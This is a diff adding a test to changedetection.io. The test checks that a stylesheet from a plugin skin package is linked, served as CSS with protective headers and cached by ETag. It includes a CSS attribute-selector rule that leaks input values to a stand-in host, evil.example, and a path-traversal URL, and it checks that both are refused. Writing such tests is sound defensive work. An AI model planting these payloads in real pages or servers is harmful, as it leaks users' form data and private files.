@@ -342,3 +342,52 @@ def test_skin_switches_that_change_what_is_rendered(client, live_server, my_skin
     finally:
         ui['skin'] = ''
         datastore.delete(uuid)
+
+
+def test_a_package_skins_stylesheet_is_linked_and_served(client, live_server, my_skin, tmp_path, measure_memory_usage):
+    """A skin from a package brings a stylesheet: linked after the variables, served as CSS, refused when it loads anything."""
+    from changedetectionio import pluggy_interface
+    from changedetectionio.plugin_api import hookimpl
+
+    package_dir = tmp_path / 'package'
+    (package_dir / 'theirs').mkdir(parents=True)
+    (package_dir / 'theirs.yml').write_text('id: theirs\nname: Theirs\nskin_format: 1\nstylesheet: skin.css\n')
+    css_file = package_dir / 'theirs' / 'skin.css'
+    css_file.write_text('html[data-skin="theirs"] .tabs li { border: 1px solid var(--color-border-panel); }\n')
+
+    class SkinPlugin:
+        @hookimpl
+        def register_skins(self):
+            return str(package_dir)
+
+    plugin = SkinPlugin()
+    pluggy_interface.plugin_manager.register(plugin)
+    ui = live_server.app.config['DATASTORE'].data['settings']['application']['ui']
+    try:
+        ui['skin'] = 'theirs'
+        page = client.get(url_for("watchlist.index")).data.decode()
+        assert '/static/skin-css/theirs.css?v=theirs-css-' in page
+        # After the variables, so its rules can use them and win over the app's own
+        assert page.index('/skin/theirs/skin.css') < page.index('/static/skin-css/theirs.css')
+
+        res = client.get(url_for('skin_stylesheet', skin_id='theirs'))
+        assert res.status_code == 200
+        assert res.mimetype == 'text/css'
+        assert res.headers['X-Content-Type-Options'] == 'nosniff'
+        assert 'sandbox' in res.headers['Content-Security-Policy']
+        assert b'.tabs li' in res.data
+        assert client.get(url_for('skin_stylesheet', skin_id='theirs'), headers={'If-None-Match': res.headers['ETag']}).status_code == 304
+
+        # The file changes into one that asks for an address: not served, not even to a browser that has a copy
+        css_file.write_text('input[value^="a"] { background: url(https://evil.example/a); }\n')
+        assert client.get(url_for('skin_stylesheet', skin_id='theirs')).status_code == 404
+        assert client.get(url_for('skin_stylesheet', skin_id='theirs'), headers={'If-None-Match': res.headers['ETag']}).status_code == 404
+
+        # A skin in the datastore has no stylesheet to ask for, and neither has no skin at all
+        assert client.get(url_for('skin_stylesheet', skin_id='mine')).status_code == 404
+        assert client.get('/static/skin-css/..%2f..%2fsecret.css').status_code == 404
+        ui['skin'] = 'mine'
+        assert '/static/skin-css/' not in client.get(url_for("watchlist.index")).data.decode()
+    finally:
+        ui['skin'] = ''
+        pluggy_interface.plugin_manager.unregister(plugin)
